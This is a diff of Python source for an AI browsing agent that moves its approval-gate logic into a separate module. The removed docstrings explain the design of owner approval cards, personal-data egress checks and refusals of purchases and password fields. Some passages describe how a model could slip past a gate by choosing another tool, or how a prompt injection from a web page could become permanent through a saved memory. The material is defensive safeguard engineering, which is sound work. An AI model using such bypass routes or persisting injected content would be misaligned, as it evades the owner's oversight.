-            if said not in found and (said, key) not in self._personal_granted:
-                found.append(said)
-        return found
+        return agent_gates.personal_pending(self, name, args, host)
 
     def _personal_in_url(self, url: str, hosts: set[str]) -> list[str]:
-        """The same question on the OTHER channel: which declared values does
-        this composed address carry, that he has not already agreed to send to
-        these hosts this task (#295 M5, amendment 1)?
-
-        **#343 fences typing, and a composed `?address=<his street>` never
-        types.** Without this arm the vouch M3 made machine-wide and permanent
-        would quietly exempt every vouched host from his third clause — which is
-        to say it would be a fiction at exactly the 17 hosts he uses most, since
-        `_searching_a_vouched_site` frees an arbitrary query there.
-
-        Both decodings, exactly as the stored-secret arm asks it: a value
-        carrying a `%` survives only one of them. And it is asked at ANY host,
-        vouched or not, for the same reason the secret arm is — he said yes to
-        searching a shop, not to handing that shop his home address.
-
-        An EMPTY host set fails closed: nothing can have been granted for a
-        destination the gate could not name, so the classes come back pending
-        rather than silently cleared by an `all()` over nothing."""
-        wanted = {_ledger_host(h) for h in hosts} or {""}
-        found: list[str] = []
-        for text in (url, urllib.parse.unquote(url)):
-            for said in secrets.personal_matches(text):
-                if said in found:
-                    continue
-                if not all((said, host) in self._personal_granted for host in wanted):
-                    found.append(said)
-        return found
+        return agent_gates.personal_in_url(self, url, hosts)
 
     def _personal_outbound(self, name: str, args: dict, hosts: set[str]) -> list[str]:
-        """The declared classes an OUTBOUND call would carry, either channel.
-
-        A search names a host and never reaches one, so the query is not an
-        address — but it IS handed to the search engine, and *his address in a
-        search box* is his data going out by any reading of his own clause. One
-        function so the egress gate cannot ask one question and card another."""
-        if name == "web_search":
-            # **ALWAYS the placeholder, never the hosts the query happens to
-            # name.** A query reaches the search engine and reaches no host at
-            # all, so keying on a mentioned host split the ledger: the same
-            # value in a second query, phrased with a different site in it,
-            # asked again — while the doc claimed the yes lasts the task.
-            wanted = {SEARCH_ENGINE_DESTINATION}
-            return [
-                said
-                for said in secrets.personal_matches(str(args.get("query", "") or ""))
-                if not all((said, host) in self._personal_granted for host in wanted)
-            ]
-        return self._personal_in_url(
-            str(args.get("url") or args.get("source") or ""), hosts
-        )
+        return agent_gates.personal_outbound(self, name, args, hosts)
 
     def _grant_personal(self, classes: list[str], hosts: list[str]) -> None:
-        """Record that he agreed these values may go to these hosts this task.
-
-        Exactly the hosts the card NAMED and exactly the classes it named — the
-        same invariant `_vouch_hosts` keeps, for the same reason: a grant wider
-        than the sentence he read is a permission nobody was shown."""
-        for said in classes:
-            for host in hosts:
-                if key := _ledger_host(host):
-                    self._personal_granted.add((said, key))
+        agent_gates.grant_personal(self, classes, hosts)
 
     def _personal_refused(self, name: str, args: dict, host: str) -> str | None:
-        """The two cases where a declared value is REFUSED rather than carded.
-
-        **Unattended, because nobody is there to check it.** The card is the
-        whole verdict for this tier — typing his address is sometimes exactly
-        the task — and a card with no reader is not a verdict, it is a delay.
-        The refusal is recorded through `_gate_outcome` like every other one.
-
-        **And a page whose address has no host**, in either origin. The card's
-        entire content is *what* and *where*; with no host the sentence would
-        have to end mid-air, which is the L8 failure #341 exists to have fixed.
-        It fails closed instead and says what was actually established.
-
-        Asked above `_browse_gate`'s branches, beside `_never_typed`, and for
-        the same reason: this is a question about the ACT of typing, so a check
-        inside a per-tool branch is a check one tool takes and the other does
-        not."""
-        # **Fails closed when the store cannot be READ (#343 F6).** An
-        # unreadable class is not an absent one, and `get_personal` returns None
-        # for both — so a locked Keychain or a refused TCC prompt used to fold
-        # to "too short", and the address was typed free with no card and no
-        # record. The sentence says exactly what was established: aish cannot
-        # tell, not that this is or is not one of his.
-        if (unreadable := secrets.personal_unreadable()) and any(
-            value for _, value in browse.typed_values(name, args)
-        ):
-            # **Two faults, two sentences (#353).** `INDEX_UNREADABLE` means the
-            # name index itself could not be read, so aish does not know what
-            # was declared — naming a class there would be a cause no line
-            # checked. Everything else is a class aish CAN name whose value the
-            # Keychain refused.
-            return _gate_outcome(
-                PERSONAL_INDEX_UNREADABLE
-                if secrets.INDEX_UNREADABLE in unreadable
-                else PERSONAL_UNREADABLE.format(
-                    what=_personal_words(sorted(unreadable))
-                ),
-                decision="blocked",
-            )
-        classes = self._personal_pending(name, args, host)
-        if not classes:
-            return None
-        what = _personal_words(classes)
-        if not host:
-            return _gate_outcome(
-                PERSONAL_NO_HOST.format(what=what), decision="blocked"
-            )
-        if self.origin != "user":
-            return _gate_outcome(
-                PERSONAL_UNATTENDED.format(what=what, host=host), decision="blocked"
-            )
-        return None
+        return agent_gates.personal_refused(self, name, args, host)
 
     def _irreversible_step(self, plan: "browse.Batch", host: str) -> str | None:
-        """Does any step of this batch press a control that SAYS it changes
-        contact details, a payout address, a credential, or closes the account?
-
-        A label, which the page writes and can therefore lie about — the weaker
-        of the two reads, and since #310 the only one made here. What a step
-        would TYPE is judged by `_never_typed`, above the gate's branches,
-        because that question is about the act and not about this tool."""
-        for step in plan.steps:
-            said = step.control.address if step.control is not None else step.target
-            if claimed := browse.irreversible(said):
-                return _gate_outcome(
-                    BROWSE_IRREVERSIBLE.format(
-                        what=browse.IRREVERSIBLE[claimed],
-                        n=repr(said),
-                        host=host or "the site",
-                    ),
-                    decision="blocked",
-                )
-        return None
+        return agent_gates.irreversible_step(self, plan, host)
 
     def _commits_here(self, control, args: dict, host: str) -> str | None:
-        """Does this press commit the owner to something (#342)?
-
-        Read off the control's own NAME — never its address, which carries row
-        text a page wrote about the row and not about the button. A link that
-        navigates is exempt, on the ground `is_mutating` already stands on.
-
-        **An unresolvable target is classified on the model's own words**, the
-        way `_committing_step` already does with `step.target`. It is the same
-        answer whichever way the sentence is reached, it is strictly the safe
-        direction — an unresolvable name presses nothing either way, so the
-        refusal costs a round trip and never a consequence — and it closes the
-        one gap the gate cannot cover from the page: when the snapshot cannot
-        resolve the target, the gate has nothing to read and the live fence in
-        `browser.browse_act` is all that is left."""
-        asked = str(args.get("target") if args.get("target") is not None else "")
-        said = (control.name or control.address) if control is not None else asked
-        claimed = browse.commits(
-            said, navigates=bool(control is not None and control.navigates)
-        )
-        if not claimed:
-            return None
-        return _gate_outcome(
-            BROWSE_COMMITS.format(
-                what=browse.COMMITS[claimed],
-                n=repr(control.address if control is not None else asked),
-                host=host or "the site",
-            ),
-            decision="blocked",
-        )
+        return agent_gates.commits_here(self, control, args, host)
 
     def _committing_step(self, plan: "browse.Batch", host: str) -> str | None:
-        """The same question over a whole batch, before any of it runs.
-
-        Beside `_irreversible_step` rather than inside it, because the two name
-        different consequences and each method's name has to stay true: a cart
-        row removed is not irreversible, and it is refused all the same."""
-        for step in plan.steps:
-            refusal = self._commits_here(step.control, {"target": step.target}, host)
-            if refusal is not None:
-                return refusal
-        return None
+        return agent_gates.committing_step(self, plan, host)
 
     def _browse_gate(self, name: str, args: dict) -> str | None:
-        """Approval gate for driving a page (#237): None = proceed, else the
-        refusal text.
-
-        Two questions, not one. **May aish use this site as him at all** —
-        asked once per site, because a card per click is a card nobody reads.
-        And **may it press THIS control** — asked every time for the ones that
-        spend money, end a contract or throw something away, and named, so the
-        card says `click "Zapłać"` rather than `click element 7`. A password
-        field is refused outright and never draws a card at all.
-
-        **The first question is asked at the first press that CHANGES
-        SOMETHING** (#295 M4). It used to be the first press full stop, and the
-        first press is almost always inert — so he authorised acting on a site
-        while looking at a tab switch or a search box. What decides it is
-        `Control.mutating`, the classifier the act-time fences already use; see
-        `_grant_is_due`.
-
-        **And it is asked at a press and not at the open**, and that is not a
-        nicety. Opening a page and reading it is what
-        `read_url` does, and reading his account was made free — so the same
-        page, fetched the other way, asked. The model chooses the tool, which
-        made the card bypassable for exactly the half it was covering and left
-        the owner with a card for a read and silence for the identical read one
-        tool over. Whichever way a page is READ is now free; the card is spent
-        on the thing `read_url` cannot do, which is press something.
-
-        **The typing fence is asked before either branch**, deliberately, and
-        it is the same lesson one paragraph up: what may be typed is a question
-        about the ACT, so asking it inside a per-tool branch is how it came to
-        hold for `browse_fill` and not for `browse_act` (#310)."""
-        if name not in BROWSE_TOOLS:
-            return None
-        host = self._browse_host(name, args)
-        refusal = self._never_typed(name, args, host)
-        if refusal is not None:
-            return refusal
-        # The third tier, in the same position and for the same reason (#343):
-        # a declared value is a question about the ACT of typing, so it is asked
-        # once, above the branches. Only its REFUSALS live here — unattended,
-        # and a page with no readable host. The attended verdict is a CARD, and
-        # it rides `_press_card` so that one press still draws one card.
-        refusal = self._personal_refused(name, args, host)
-        if refusal is not None:
-            return refusal
-        # Opening a page, and re-reading the one already open — whole, one
-        # section of it, or just its section index — are reads.
-        reading = name == "browse" or (
-            name == "browse_act"
-            and str(args.get("action", "")) in ("read", "sections")
-        )
-        if name == "browse_fill":
-            return self._browse_batch_gate(args, host)
-        if name == "browse_act":
-            current = self._browse_view.shown
-            if current is None:
-                return _gate_outcome(BROWSE_NO_PAGE, decision="blocked")
-            control = self._browse_target(args)
-            if control is not None and control.kind == browse.PASSWORD:
-                return _gate_outcome(
-                    BROWSE_NO_PASSWORDS.format(
-                        n=repr(control.address), host=host or "the site"
-                    ),
-                    decision="blocked",
-                )
-            if control is not None and (
-                claimed := browse.irreversible(control.address or control.name)
-            ):
-                return _gate_outcome(
-                    BROWSE_IRREVERSIBLE.format(
-                        what=browse.IRREVERSIBLE[claimed],
-                        n=repr(control.address),
-                        host=host or "the site",
-                    ),
-                    decision="blocked",
-                )
-            if not reading and (refusal := self._commits_here(control, args, host)):
-                return refusal
-        if not host or reading:
-            return None
-        if self.approve_tool is None:
-            return _gate_outcome(
-                BROWSE_NO_APPROVER.format(host=host), decision="blocked"
-            )
-        control = self._browse_target(args) if name == "browse_act" else None
-        own = control is not None and self._needs_its_own_card(control)
-        # #295 M4: the grant is collected on the first press that CHANGES
-        # something, not on the first press. A control that draws a card of its
-        # own is consequential by construction — a card shown without the grant
-        # being taken would ask him twice for one site.
-        due = self._grant_is_due(own or self._press_changes_something(name, args, control))
-        # Named on the card whenever it draws one of its own, and — since M4 —
-        # whenever it is the consequential press the grant is being collected
-        # on. Never on a granted site that needs no card of its own: the grant
-        # already answered for it, and that path stays exactly as it was.
-        if control is None or not (own or (due and not self._site_granted(host))):
-            return self._press_card(name, args, host, grant_due=due)
-        # Named, every time, and never folded into the driving grant: this is
-        # the click the owner would want to have been asked about.
-        # The ROW rides the card, not just the address: on a results page the
-        # difference between the flight the owner wanted and the one beside it
-        # is the price and the time, and a card he cannot check against what he
-        # asked for is a card he taps through.
-        what = f"{args.get('action', 'click')} {control.kind} {control.address!r}"
-        if said := control.row_note():
-            what += f" ({said})"
-        what += f" on {host}"
-        if held := self._form_note(control):
-            what += f"\n{held}"
-        return self._press_card(name, args, host, what, grant_due=due)
+        return agent_gates.browse_gate(self, name, args)
 
     def _press_changes_something(self, name: str, args: dict, control) -> bool:
-        """Would this call change something — `Control.mutating`, asked of the
-        control the press actually LANDS on (#295 M4).
-
-        Almost always that is the control the model named. The exception is the
-        one `_submitting_control` already exists for: `browse_act(action="type",
-        submit=True)` presses Enter, which sends the form around the field, and
-        a FIELD is never `mutating` — typing changes nothing until something is
-        pressed. Read off the named control alone, Enter would be inert while
-        clicking that same form's own button is not, and the difference between
-        them is an argument the model chooses. That is the shape this file has
-        twice had to remove (#287, #310): a fence that a tool or a flag can
-        walk around is a fence for one of the paths it covers.
-
-        So the Enter case is judged by the form's own submit control, which is
-        where `Control.mutating` already carries the GET/POST answer — a search
-        box sending `?q=` stays inert, a POST form does not. **No new
-        classifier**: the same predicate, asked about the right control.
-
-        It FAILS CLOSED, for the reason `_submitting_control` does: an explicit
-        `submit=True` is the model asking to send, so a form this cannot see
-        into is treated as one that changes something. Being wrong costs the
-        card the owner is shown today; the other direction costs the grant.
-
-        **A field carrying no form identity fails closed too, rather than being
-        answered by the rest of the page.** An earlier draft looked at every
-        submit on the page when `Control.form` was empty, which decided the
-        question by whether some UNRELATED form happened to be a GET — an answer
-        arrived at by coincidence. Empty means the enumeration saw no `el.form`,
-        and the honest reading of that is that this code does not know what
-        Enter would send."""
-        if control is not None and control.mutating:
-            return True
-        if name != "browse_act" or not args.get("submit"):
-            return False
-        if str(args.get("action", "click") or "click") != "type":
-            return False
-        shown = self._browse_view.shown
-        if shown is None or control is None:
-            return True
-        form = getattr(control, "form", "")
-        if not form:
-            return True
-        sends = [o for o in shown.controls if o.submits and o.form == form]
-        return not sends or any(o.mutating for o in sends)
+        return agent_gates.press_changes_something(self, name, args, control)
 
     def _grant_is_due(self, changes: bool) -> bool:
-        """Is THIS press the one that collects the site grant (#295 M4)?
-
-        **The grant was collected on the first press, and the first press is
-        almost always inert** — so the owner was asked to authorise *act on this
-        site as you* while looking at a control that does nothing. Measured
-        against his own log, every driving card since 2026-08-24 that came from
-        the site card was one of these: a tab switch (`Przełącz lokal`, three
-        times), a search button, a tracking-number field, a search box, a
-        passenger stepper, an airport field. Ten cards, not one of which changed
-        anything. P1 says consent attaches to what changes for him; a card in
-        front of a control that changes nothing is the false positive that
-        teaches the tap waiting on the purchase.
-
-        So the question moves to the first press that is CONSEQUENTIAL. An inert
-        press proceeds with no card and grants nothing — *nothing*, because a
-        grant quietly recorded on an inert press is the same defect wearing a
-        nicer face: it would spend the consent without ever asking for it.
-
-        **Consequential is `Control.mutating` and no new classifier.** That is
-        already the answer to *would pressing this change something the owner
-        would mind* — a non-GET (or method-absent) form submit, or a worded
-        label — and it is already the fence `browser.browse_act` and
-        `plan_batch` enforce at act time. A second predicate here would be a
-        second opinion about the same question, and the two would drift.
-
-        **Unattended sessions keep today's strictness**, and this is the whole
-        of that difference: nobody is going to read the answer, so the card
-        cannot be justified by his attention and is not thinned by its absence.
-        Every press there is treated as due, exactly as before."""
-        if self.origin != "user":
-            return True
-        return changes
+        return True if self.origin != "user" else changes
 
     def _press_card(
-        self, name: str, args: dict, host: str, what: str = "",
-        *, grant_due: bool = True,
+        self, name: str, args: dict, host: str, what: str = "", *, grant_due: bool = True
     ) -> str | None:
-        """The ONE card a press draws — its own, the site grant, or both at once.
-
-        **The card the owner demonstrably reads, and what it grants.** One
-        flight search drew FIVE cards — the grant, two form-fills, a date
-        picker's "Confirm" and the search press — none of which bought
-        anything, and a fence that fires five times a search is one he has
-        already learned to tap through by the time it matters. The fix is not
-        to reclassify submits behind his back: a card tapped blind records a
-        consent he never gave, so the win has to come from moving the decision,
-        not from thinning it. So the card says what riding it means — and says
-        it as READING, which is what he means when he approves it and what the
-        floor below makes true (#287).
-
-        **And a press that draws its own card no longer draws a second one for
-        the site (#295 M1).** The two questions used to be asked in sequence,
-        so `Accept Jai Paliwal's invitation` was carded at 22:07:07 and again
-        at 22:07:12. They are one decision — he is agreeing to this press, on
-        this site, as him — and asking it twice does not make either answer
-        better informed, it only spends the attention the second card needed.
-        Nothing is thinned to buy it: the grant sentence rides along in the
-        same clauses `SITE_GRANT` states it in, and `_grant_site` records it
-        exactly as before.
-
-        **And since #295 M4 the grant clause appears only when the press is
-        CONSEQUENTIAL** — `grant_due`, decided by `_grant_is_due`. An inert
-        press on a site with no grant draws no card and records no grant; the
-        second half of that matters as much as the first, because a grant taken
-        silently is a consent nobody was asked for.
-
-        **A third clause, on the same terms: what this press would SEND (#295
-        M3).** A submit carrying values aish typed at a host with no vouch is
-        the driven twin of a composed query URL, and it asks the same question
-        and collects the same vouch — see `_driven_finding`. It rides here for
-        the reason the grant does: it is the same press, so it is one card, and
-        it is the ONE function both press gates already route through, so the
-        two tools cannot drift on how often he is asked. It is also the only
-        place downstream of every refusal, which matters — a card in front of an
-        action that is about to be refused anyway is how a card stops meaning
-        anything.
-
-        The clauses grant DIFFERENT things and record separately: `_grant_site`
-        writes the suffix-matched press grant, `_vouch_hosts` writes the
-        exact-matched send vouch, and neither set is ever filled from the other.
-
-        Joined with a dash when the card is one line and a newline when it is
-        not, because a card carrying a form's held values or a batch's steps is
-        already a block, and running the grant onto the end of its last value
-        would read as part of that value."""
-        granted = self._site_granted(host)
-        sending, sent_values = self._driven_send(name, args)
-        # The EXACT host the FORM would send to, never `host` — which is the
-        # page the button sits on, and says nothing about where it posts
-        # (#346). The send vouch is also exact-matched where the press grant is
-        # suffix-matched, so the two clauses of one card may legitimately spell
-        # the same site differently (see `_driven_host`).
-        send_host = self._driven_host(name, args)
-        # An inert press on a site with no grant asks nothing and RECORDS
-        # nothing (#295 M4) — see `_grant_is_due`. The send clause below is a
-        # different question about a different grant, so it still fires here:
-        # a GET submit is inert, and carrying the owner's mail into somebody
-        # else's query string is exactly what M3 exists to ask about.
-        asking = not granted and grant_due
-        # A FOURTH clause, on exactly the terms the third arrived on (#343):
-        # one of his declared values is about to be typed here. It rides this
-        # function because both press gates route through it, so `browse_fill`
-        # and `browse_act(action="type")` cannot drift on how often he is asked;
-        # because it is downstream of every refusal, so the card never stands in
-        # front of an action that was going to be refused anyway; and because
-        # M1's law is one press, one card.
-        typing = self._personal_pending(name, args, host)
-        if not asking and not what and not sending and not typing:
-            return None
-        clauses = [what] if what else []
-        if asking:
-            clauses.append(
-                SITE_GRANT_RIDER.format(host=host) if clauses
-                else SITE_GRANT.format(host=host)
-            )
-        if sending:
-            # The values themselves ride below the sentence, because a count is
-            # the finding and the values are what make it checkable at a glance
-            # — the only condition epic #295 P2 lets a card exist under.
-            clauses.append(
-                (SEND_GRANT_RIDER if clauses else SEND_GRANT).format(
-                    host=send_host, finding=sending
-                )
-            )
-            if note := self._driven_note(sent_values):
-                clauses.append(note)
-        if typing:
-            # Named on the card and NEVER quoted: the class and the host are
-            # what a line established, and the value itself is the thing this
-            # clause exists to keep off the wire. A card that printed his
-            # address into an approval record would be the leak, in the log
-            # rather than on somebody's server.
-            clauses.append(
-                (PERSONAL_GRANT_RIDER if clauses else PERSONAL_GRANT).format(
-                    what=_personal_words(typing), host=host
-                )
-            )
-        preview = clauses[0]
-        for clause in clauses[1:]:
-            preview += ("\n" if "\n" in preview or "\n" in clause else " — ") + clause
-        if what and asking:
-            denial = BROWSE_ACTION_AND_SITE_DENIED.format(what=what, host=host)
-        elif what:
-            denial = BROWSE_ACTION_DENIED.format(what=what)
-        elif asking:
-            denial = BROWSE_DENIED.format(host=host)
-        else:
-            denial = ""
-        if sending:
-            denial = (denial + " " if denial else "") + SEND_DENIED.format(
-                host=send_host
-            )
-        if typing:
-            denial = (denial + " " if denial else "") + PERSONAL_DENIED.format(
-                what=_personal_words(typing)
-            )
-        refusal = self._browse_approval(name, args, preview, denial)
-        if refusal is not None:
-            return refusal
-        if asking:
-            self._grant_site(host)
-        if sending:
-            # The SAME vouch a composed address collects, recorded the same way
-            # — the two grants stay disjoint (`_grant_site` above writes the
-            # other one), and neither is ever filled from the other. Exactly the
-            # host the clause NAMED, which is residual (c)'s invariant.
-            #
-            # …unless the clause named the PLACEHOLDER, which is not a host and
-            # must never enter a store that is machine-wide and permanent
-            # (#346). A yes there answers for this one press and vouches
-            # nothing, because aish cannot say what it would be vouching for.
-            # Filtered at the one call site that writes it, exactly as
-            # `SEARCH_ENGINE_DESTINATION` is, and pinned by a test.
-            self._vouch_hosts(
-                [] if send_host == UNREADABLE_DESTINATION else [send_host]
-            )
-        if typing:
-            # Per (class, host), for this task — exactly what the clause said,
-            # and no wider. It is the SAME ledger the composed-address arm reads
-            # and writes: one value, one destination, one question.
-            self._grant_personal(typing, [host])
-        return None
+        return agent_gates.press_card(self, name, args, host, what, grant_due=grant_due)
 
     def _form_note(self, control) -> str:
-        """What the form this press would send is HOLDING, for the card.
-
-        The card said what was about to be pressed and never what was about to
-        be SENT — and that is the half that can have gone stale, because
-        filling needs no approval and a page is free to reset a date between
-        the fill and the submit.
-
-        Read LIVE, falling back to the picture the gate already has, and the
-        card says which of the two it is showing: a value read a minute ago and
-        presented as current is the failure this exists to prevent, so it must
-        not be able to happen silently."""
-        if not getattr(control, "form", ""):
-            return ""
-        live = browser.browse_fields(key=self._browse_view.key)
-        if live:
-            fresh = browse.resolve(live, control.address).control
-            if fresh is not None:
-                return browse.form_note(browse.form_values(live, fresh))
-        shown = self._browse_view.shown
-        if shown is None:
-            return ""
-        note = browse.form_note(browse.form_values(shown.controls, control))
-        return note and note.replace(
-            "this form currently holds:",
-            "this form held, when aish last looked (it could not re-read it now):",
-        )
+        return agent_gates.form_note(self, control)
 
     def _needs_its_own_card(self, control) -> bool:
-        """Does this control draw a card of its own, on top of the grant?
-
-        Two reasons, and only one of them is grantable. A NAME that says it
-        sends, saves or signs draws a card whatever the owner granted — that is
-        the floor the grant explicitly does not cover. A nondescript form submit
-        is what the grant is FOR… unless the page itself shows it commits
-        something, and then every submit is carded again.
-
-        Nothing here decides what happens to a name that says it BUYS or
-        DELETES: since #342 the gate has already refused it, above, and this is
-        never reached for one.
-
-        Evidence is read in the escalating direction ONLY. Absence proves
-        nothing: a card-on-file checkout has no payment field at all, a
-        provider's card form sits in a cross-origin frame aish cannot see into,
-        and a BLIK confirmation is one six-digit box and a button. Because it
-        can only ever tighten, a page that lies about it makes aish more
-        careful and never less."""
-        if control.worded:
-            return True
-        if (
-            browse.shows_or_hides(
-                browse.discloses(control.declares),
-                submits=control.submits, in_modal=control.in_modal,
-            )
-            and browse.matched_words(control.name)
-            and self._browse_view.commit_evidence()
-        ):
-            # A declared show/hide toggle is a read — except on a page that
-            # shows it is a checkout, where its name is taken at its word
-            # again. Escalating only, like the line below.
-            return True
-        if not control.mutating:
-            return False
-        return bool(self._browse_view.commit_evidence())
+        return agent_gates.needs_its_own_card(self, control)
 
     def _browse_batch_gate(self, args: dict, host: str) -> str | None:
-        """One card for a whole form (#251).
-
-        The batch is validated BEFORE it is offered, so a card is never drawn
-        for something that cannot run — and a batch carrying a password is
-        refused outright, exactly as a single action is. Filling needs no card
-        at all: typing has never been mutating, so a batch with no committing
-        step rides the host grant like any other read — and since #295 M4 it
-        does not COLLECT that grant either, because a batch that changes nothing
-        is not a thing to ask permission for.
-
-        What this batch would TYPE was already judged by `_never_typed`, above
-        `_browse_gate`'s branches: it is a question about the act, and it is the
-        one thing here that must not be answered per tool (#310)."""
-        current = self._browse_view.shown
-        if current is None:
-            return _gate_outcome(BROWSE_NO_PAGE, decision="blocked")
-        plan = browse.plan_batch(current.controls, list(args.get("steps") or []))
-        if plan.problem:
-            return _gate_outcome(
-                f"NOT EXECUTED: {plan.problem}", decision="blocked"
-            )
-        # Checked on the WHOLE batch before any of it runs, and before the card
-        # is composed: the committing press is last by construction, so a batch
-        # refused here has typed nothing, pressed nothing, and left nothing
-        # half-sent.
-        if refusal := self._irreversible_step(plan, host):
-            return refusal
-        if refusal := self._committing_step(plan, host):
-            return refusal
-        if not host:
-            return None
-        if self.approve_tool is None:
-            return _gate_outcome(
-                BROWSE_NO_APPROVER.format(host=host), decision="blocked"
-            )
-        own = any(
-            step.control is not None and self._needs_its_own_card(step.control)
-            for step in plan.steps
-        )
-        # The same move as the single press (#295 M4): a batch of purely inert
-        # steps — type, choose, pick a date, press a GET search — asks nothing
-        # and grants nothing, and a batch containing a consequential step asks
-        # once, naming the batch. `batch_is_mutating` is the one owner of *does
-        # this batch change something*, shared with the sight-unseen fence.
-        due = self._grant_is_due(own or browse.batch_is_mutating(plan))
-        if not own and not (due and not self._site_granted(host)):
-            return self._press_card("browse_fill", args, host, grant_due=due)
-        what = plan.card(host)
-        committing = next(
-            (
-                step.control for step in reversed(plan.steps)
-                if step.control is not None and step.control.mutating
-            ),
-            None,
-        )
-        if committing is not None and (held := self._form_note(committing)):
-            what += f"\n{held}"
-        # `due` is provably True on this path — `own` implies it, and the only
-        # other way here is `due and not granted`. Passed explicitly anyway, so
-        # the grant clause can never desync from the decision that reached it if
-        # the condition above is ever changed.
-        if (
-            what in self._approved_batches
-            and self._site_granted(host)
-            # …and nothing is about to be SENT that has not been vouched for.
-            # A remembered batch answers only for the batch, exactly as the
-            # clause below says about the site grant: a yes given before the
-            # address question reached driving (#295 M3) cannot be read as a
-            # yes to a question that was never on the card.
-            and not self._driven_finding("browse_fill", args)
-            # …and nothing declared is about to be TYPED that he has not agreed
-            # to send here this task (#343). Same rule, same reason: a yes given
-            # for the batch before the value question existed cannot be read as
-            # a yes to a question that was never on the card.
-            and not self._personal_pending("browse_fill", args, host)
-        ):
-            # The SAME form, the same values, the same committing press — this
-            # is the retry of a batch that stopped part-way, and one of the
-            # five cards that search drew was exactly this asked twice. A yes
-            # covers the thing it was given for; asking again for it teaches
-            # him the card means nothing.
-            #
-            # The site is asked about too, because a remembered batch answers
-            # only for the batch: a yes given before the grant existed cannot
-            # be read as a yes to the grant that was never on the card.
-            return None
-        refusal = self._press_card("browse_fill", args, host, what, grant_due=due)
-        if refusal is None:
-            self._approved_batches.add(what)
-        return refusal
+        return agent_gates.browse_batch_gate(self, args, host)
 
     def _browse_target(self, args: dict):
-        """The control a browse_act names, off the snapshot THIS CHAT was shown.
+        return agent_gates.browse_target(self, args)
 
-        One resolver for the gate, the echo and the call, so the card can never
-        name one control while another is pressed — and it reads this chat's
-        own view, so it can never name a control on another chat's page
-        (#272)."""
-        current = self._browse_view.shown
-        if current is None:
-            return None
-        # Reference-aware (#364 safety fix): a `press:cN·nonce` target is
-        # validated and resolved to its control HERE, so the gate, the echo and
-        # the call see the SAME control. Resolving the raw `press:` string
-        # matched nothing, so a control pressed by reference reached no commit
-        # refusal and no card.
-        return browse.resolve_ref_or_name(
-            current.controls,
-            getattr(current, "revealable", None),
-            args.get("target"),
-            getattr(self._browse_view, "refs", None),
-        ).control
-
-    def _browse_approval(
-        self, name: str, args: dict, preview: str, denial: str
-    ) -> str | None:
-        """One approval card for a browse call. None = approved."""
-        # A batch and a single press are different gates and the census has to
-        # be able to tell them apart — inferring one from a label is exactly
-        # what went wrong with `Przełącz lokal`.
-        gate = ASKED_BY_BATCH if name == "browse_fill" else ASKED_BY_PRESS
-        decision = self._ask_owner(gate, name, args, preview)
-        if isinstance(decision, Denied):
-            self._arm_stop_gate(decision.comment)
-            return _gate_outcome(
-                _with_feedback(denial, decision.comment, card_said=preview),
-                decision="denied",
-                comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            return _gate_outcome(
-                _tool_held(name, decision.comment, card_said=preview),
-                decision="held",
-                comment=decision.comment,
-            )
-        if decision is None or decision is False:
-            return _gate_outcome(denial, decision="denied")
-        return None
+    def _browse_approval(self, name: str, args: dict, preview: str, denial: str) -> str | None:
+        return agent_gates.browse_approval(self, name, args, preview, denial)
 
     def _remember_about(self, args: dict) -> str:
         """`remember(about="<kind>:<name>")` (slice 2): one line into that
@@ -14593,62 +10556,7 @@ class Agent:
         return result
 
     def _knowledge_gate(self, name: str, args: dict) -> str | None:
-        """Gate for remember/forget_memory (#196): None = proceed, else the
-        refusal/hold text for the model. An UNTAINTED attended turn returns on
-        the first line, so saving a fact there is byte-identical to before —
-        no new prompt, no new path.
-
-        Deletion is refused STRUCTURALLY rather than held on a card: there is
-        no unattended case where autonomously deleting the owner's knowledge is
-        the answer, so a card would only park the worker on a question already
-        decided (the curate pass's intended path is proposing retirement in its
-        summary). Saving holds, because a triggered session does legitimately
-        learn things and the owner should see what lands in the corpus. Verdict
-        semantics mirror _egress_gate / _dispatch_plugin_tool (#81) exactly.
-
-        **Taint reaches here too, and this is where an injection becomes
-        PERMANENT.** A memory is retrieved into every future session, so a fact
-        written while the model was echoing a page outlives the page, the task
-        and the session that read it. An attended turn that has read the open
-        web therefore holds a save on a card — one of the few places a card is
-        still worth spending, because it is rare and it is checkable at a
-        glance. Deletion holds there too rather than being refused outright:
-        attended, "forget that" is a thing the owner legitimately says."""
-        tainted_attended = self.origin == "user" and self._tainted
-        if (self.origin == "user" and not self._tainted) or (
-            name not in KNOWLEDGE_WRITE_TOOLS
-        ):
-            return None
-        slug = str(args.get("name", "") or "").strip() or "(unnamed)"
-        if self.approve_tool is None:
-            return _gate_outcome(REMEMBER_NO_APPROVER, decision="blocked")
-        what = "save the memory" if name == "remember" else "delete the memory"
-        who = (
-            f"this turn has read {self._what_the_turn_read()}, and now wants to"
-            if tainted_attended
-            else f"automated session ({self.origin}) wants to"
-        )
-        preview = (
-            f"{who} {what} {slug} — a memory persists into every future "
-            "session and is retrieved automatically"
-        )
-        decision = self._ask_owner(ASKED_BY_KNOWLEDGE, name, args, preview)
-        if isinstance(decision, Denied):
-            self._arm_stop_gate(decision.comment)
-            return _gate_outcome(
-                _with_feedback(REMEMBER_DENIED, decision.comment, card_said=preview),
-                decision="denied",
-                comment=decision.comment,
-            )
-        if isinstance(decision, Approved):
-            return _gate_outcome(
-                _tool_held(name, decision.comment, card_said=preview),
-                decision="held",
-                comment=decision.comment,
-            )
-        if decision is None or decision is False:
-            return _gate_outcome(REMEMBER_DENIED, decision="denied")
-        return None
+        return agent_gates.knowledge_gate(self, name, args)
 
     def note_owner_hosts(self, text: str) -> None:
         """Fold hosts from owner-authored text into egress provenance. Called
@@ -17606,278 +13514,18 @@ class Agent:
     }
 
     def _create_skill(self, args: dict) -> str:
-        """Save or update a skill (#380). skills.plan_skill composes the file
-        and resolves its path without touching disk; the write then goes
-        through the same diff-approval gate as write_file — so this holds
-        exactly the approval surface skill writes always had, minus the shell
-        hunt for the file that used to precede them. The near-duplicate gate
-        covers skills here for the first time; its verdicts land as
-        `admission` records with target "skill" (contract §3.7)."""
-        name = str(args.get("name", "")).strip()
-        disabled = args.get("disabled")
-        dropped_keywords: list[str] = []
-        kept_existing: list[bool] = []
-
-        def keywords_dropped(dropped: list[str], kept: bool) -> None:
-            dropped_keywords.extend(dropped)
-            kept_existing.append(kept)
-
-        path, text, refusal = skills.plan_skill(
-            name,
-            str(args.get("description", "") or ""),
-            str(args.get("content", "") or ""),
-            keywords=str(args.get("keywords", "") or ""),
-            cwd=self.cwd,
-            semantic=self.semantic.scores if self.semantic is not None else None,
-            force=bool(args.get("force", False)),
-            expires=str(args.get("expires", "") or "") or None,
